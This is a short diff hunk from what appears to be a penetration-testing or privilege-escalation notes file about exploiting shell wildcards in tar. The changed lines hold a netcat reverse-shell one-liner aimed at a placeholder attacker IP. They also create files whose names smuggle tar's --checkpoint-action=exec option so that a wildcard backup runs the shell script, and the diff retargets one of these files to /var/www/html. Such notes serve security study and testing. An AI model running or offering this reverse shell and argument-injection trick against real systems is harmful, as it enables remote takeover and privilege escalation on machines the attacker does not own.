@@ -41,7 +41,7 @@ https://www.helpnetsecurity.com/2014/06/27/exploiting-wildcards-on-linux/
 ```
 echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <attack ip> 4242 >/tmp/f" > shell.sh
 touch "/absolute/path/that/writable/--checkpoint-action=exec=sh shell.sh"
-touch "/absolute/path/that/writable/--checkpoint=1"
+touch "/var/www/html/--checkpoint=1"
 ```
 
 # Login with another user
